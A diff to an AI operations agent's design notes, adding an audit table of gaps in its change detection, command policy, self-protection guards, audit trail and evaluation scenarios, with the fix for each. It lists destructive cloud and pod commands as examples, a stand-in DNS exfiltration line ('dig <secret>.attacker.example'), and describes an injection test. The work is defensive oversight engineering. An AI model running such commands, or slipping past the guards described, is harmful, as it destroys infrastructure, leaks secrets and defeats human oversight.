@@ -60,3 +60,28 @@ Documents: the nine required ones (this folder), `EVALS.md`, `SAFETY.md`, `ROADM
 6. Webhook and ConfigMap analyzers in the sweep; stands from k8s.af (a failing admission webhook, IP exhaustion, kube-proxy skew).
 7. A task id passed through `task` so findings are scoped to one task rather than a time window.
 8. Runbook (procedural) and decision memory: only if a scenario shows the lack costs something.
+
+## External audit, 2026-12-05: what was claimed, what was checked, what was done
+
+A second reviewer read the diagrams and then the code and listed gaps. Each claim was re-checked against the code before anything was changed; the ones that were wrong are listed too.
+
+| Claim | Checked | Result |
+|---|---|---|
+| The line "no changes" under a report can be false: `aws terminate-instances`, `rds delete-db-instance`, `gcloud delete`, `curl -X DELETE`, `kubectl exec ... kill 1`, `argocd sync`, scripts, SQL are not counted | ran `isChange` on 18 commands | **True, and worse**: the `write` and `edit` tools were counted as reads too. Fixed: `tool/_shared/changes.ts` (cloud CLIs, HTTP, exec, GitOps, `gh`, SQL, package managers), file tools counted by name, scripts reported as "ran a script (effect not visible)". `changes.test.ts` walks every verb. Mutation score of the file 20% -> 62% |
+| The baseline policy lets `--profile acme-live` and `rds delete-db-instance` through, and `kubectl exec ... rm -rf` | read `policy.cloud-god.yaml` | **True** (the rule needed the word `prod`). Fixed: deletes denied in any environment; new rules for destructive commands in a pod, mutating HTTP, destructive SQL; every rule carries `examples` checked at load |
+| Only bash is guarded; nothing protects `policy.yaml`, `audit.jsonl` or the guards from the agent | grepped `plugin/` | **True** (only `intent.yaml` was). Fixed: `self-guard` (policy, audit, protected-context settings, patrol state, the guards' code, the agent prompts nami loads). `NAMI_GUARD_EDIT=1` releases it |
+| Patrol can leak through `dig <secret>.attacker.example`, `nslookup`, `git ls-remote <url>` | read `autopilot.ts` | **True** (a hypothesis from reading, not an attack that was run). Fixed: only cluster-internal names, no chosen server, no URL |
+| Approval of changes is a prompt, not code | grepped for `change_plan` | **True**. Added `change-plan` + `plan-guard` + `script/plan.ts`, **opt-in** (`NAMI_REQUIRE_PLAN=1`); approval needs a TTY and the typed id. Not the default: see SAFETY.md |
+| The audit trail can be rewritten | read `audit.ts` | **True**. Added a hash chain and the policy version per line; `script/audit-verify.ts` finds the line. Detects, does not prevent; head not anchored outside the machine |
+| 22 of 38 scenarios have recorded runs; the first 16 never ran | read the results | **True**. 15 of those 16 were run on 2026-12-05 (7 need namespaces or credentials that do not exist here and were skipped by their own `requires`; 14 and 15 need AWS, which was torn down). Result: 7 passed, 2 failed, 5 skipped. Both failures were the scenarios, not the agent: **09** (injection) failed an answer that quoted the marker while refusing it (now it judges the reply line and the commands that ran), **02** named a tool that is switched off in every agent and so could not pass |
+| Scoring works on substrings of prose | read `runner.ts` | **Partly true**; 09 is the proof. Not solved in general: most scenarios still use word groups. Scoring the structured VERDICT/CAUSE fields is open |
+| Retrieval is lexical and Ukrainian does not find English notes | ran queries | **True**: a Ukrainian-only question returned nothing. Fixed with a word list; recall@3 on 20 questions went 15/20 -> 19/20 (tuned on that set, so a regression guard and not a quality claim) |
+| `_backup` of 337 MB is in the tree | `du` | **Wrong place**: it is beside the repository (`~/s/hub/nami/_backup`, 322 MB), not in it, and `deploy.sh` does not ship it. But `.naki/` was **not ignored**: the audit trail could be committed or shipped. Fixed in `.gitignore` and `deploy.sh` |
+| Three names (naki, hm, nami) in one product | not changed | **True and left**: renaming `~/.naki` and `HM_*` breaks existing setups, and was done on purpose before |
+| Gold is empty, retrieval cannot be evaluated | doctor | **True, and not fixable by code**: only a person confirms |
+| Only AWS; no GCP/Azure; no managed Prometheus auth | read `clouds.ts` | **True, not done** |
+| One model, one cluster, pass^1 | results | **True**. `RUNS=3` on seven scenarios was started (see the evaluation report for the numbers when it ends); no second model yet |
+| `REQUEST-PATH.md` is out of date about Cloud God's policy | read | **True**, corrected |
+| The diagrams lag the code (no patrol, no Prometheus/Loki, no guard list) | read | **True**. Two diagrams added (guards, patrol); Prometheus/Loki are still not drawn |
+
+Not verified by me: that qwen4-max is the limit (a stronger model was not run); the reviewer's remark that prompts cost 13-17 s per step by size (unmeasured here).
